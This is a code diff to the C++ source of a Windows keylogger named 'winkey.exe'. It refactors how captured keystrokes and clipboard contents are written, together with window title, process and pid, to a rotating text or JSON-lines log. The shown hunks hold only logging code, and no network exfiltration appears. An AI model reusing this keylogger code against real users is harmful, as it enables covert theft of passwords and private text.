@@ -1,4 +1,4 @@
-﻿// Tinky Winky - winkey.exe (C++)
+// Tinky Winky - winkey.exe (C++)
 //
 // Contents:
 //   key_rule / kKeyRules / find_key     the token table
@@ -9,7 +9,7 @@
 //   keylogger::handle_key      classify -> filter -> convert -> append
 //   keylogger::context_muted   cached foreground check, refresh on change
 //   keylogger::flush_current / write_queue / write_block   memory -> disk
-//   keylogger::write_json_record  escaped JSON-lines output
+//   keylogger::write_record     text or escaped JSON-lines output
 //   keylogger::reload          live tinky.ini reload
 //   keylogger::run_self_test   synthetic keystrokes through the real pipeline
 //
@@ -597,17 +597,38 @@ private:
         current_.text.reserve(kBufferChars);
     }
 
-    // One JSON object per record. Escapes are applied to every text field, so
-    // titles and clipboard contents cannot break the JSON syntax.
-    void write_json_record(const SYSTEMTIME& when, std::wstring_view type,
-                           std::wstring_view title, std::wstring_view process,
-                           DWORD pid, std::wstring_view text) {
-        const std::wstring line = std::format(
-            L"{{\"ts\":\"{}\",\"type\":\"{}\",\"title\":\"{}\",\"process\":\"{}\","
-            L"\"pid\":{},\"text\":\"{}\"}}\r\n",
-            text::json_timestamp(when), type, text::json_escape(title),
-            text::json_escape(process), pid, text::json_escape(text));
-        log_file(cfg_.log_path, cfg_.max_size_kb).append(line);
+    // One writer for keyboard blocks and clipboard snapshots: rotate once, then
+    // emit either the text header or one escaped JSON object line.
+    void write_record(const SYSTEMTIME& when, std::wstring_view type,
+                      std::wstring_view title, std::wstring_view process,
+                      DWORD pid, std::wstring_view text) {
+        const log_file log(cfg_.log_path, cfg_.max_size_kb);
+        log.rotate_if_needed();
+        if (cfg_.json_output) {
+            log.append(std::format(
+                L"{{\"ts\":\"{}\",\"type\":\"{}\",\"title\":\"{}\",\"process\":\"{}\","
+                L"\"pid\":{},\"text\":\"{}\"}}\r\n",
+                text::json_timestamp(when), type, text::json_escape(title),
+                text::json_escape(process), pid, text::json_escape(text)));
+            return;
+        }
+        const std::wstring date = text::format_date(when);
+        const std::wstring time = text::format_time(when);
+        const std::wstring header =
+            process.empty()
+                ? std::format(L"[{} {}] - '{}' (pid {})\r\n", date, time, title, pid)
+                : std::format(L"[{} {}] - '{}' ({}, pid {})\r\n", date, time, title,
+                              process, pid);
+        log.append(header);
+        if (type == L"clipboard") {
+            log.append(L"[CLIPBOARD]: ");
+        }
+        log.append(text);
+        log.append(L"\r\n");
+    }
+
+    void write_block(const block& item) {
+        write_record(item.when, L"keys", item.title, item.process, item.pid, item.text);
     }
 
     void write_clipboard(std::wstring_view text) {
@@ -620,48 +641,8 @@ private:
         if (ctx_.muted) {
             return;
         }
-        const SYSTEMTIME when = text::local_now();
-        const log_file log(cfg_.log_path, cfg_.max_size_kb);
-        log.rotate_if_needed();
-
-        if (cfg_.json_output) {
-            write_json_record(when, L"clipboard", ctx_.title, ctx_.process, ctx_.pid, text);
-            return;
-        }
-
-        const std::wstring date = text::format_date(when);
-        const std::wstring time = text::format_time(when);
-        const std::wstring header =
-            ctx_.process.empty()
-                ? std::format(L"[{} {}] - '{}' (pid {})\r\n", date, time, ctx_.title, ctx_.pid)
-                : std::format(L"[{} {}] - '{}' ({}, pid {})\r\n", date, time, ctx_.title,
-                              ctx_.process, ctx_.pid);
-
-        log.append(header);
-        log.append(L"[CLIPBOARD]: ");
-        log.append(text);
-        log.append(L"\r\n");
-    }
-
-    void write_block(const block& item) {
-        const log_file log(cfg_.log_path, cfg_.max_size_kb);
-        log.rotate_if_needed();
-        if (cfg_.json_output) {
-            write_json_record(item.when, L"keys", item.title, item.process, item.pid,
-                              item.text);
-            return;
-        }
-        const std::wstring date = text::format_date(item.when);
-        const std::wstring time = text::format_time(item.when);
-        const std::wstring header =
-            item.process.empty()
-                ? std::format(L"[{} {}] - '{}' (pid {})\r\n", date, time, item.title, item.pid)
-                : std::format(L"[{} {}] - '{}' ({}, pid {})\r\n", date, time, item.title,
-                              item.process, item.pid);
-
-        log.append(header);
-        log.append(item.text);
-        log.append(L"\r\n");
+        write_record(text::local_now(), L"clipboard", ctx_.title, ctx_.process,
+                     ctx_.pid, text);
     }
 
     void write_queue() {
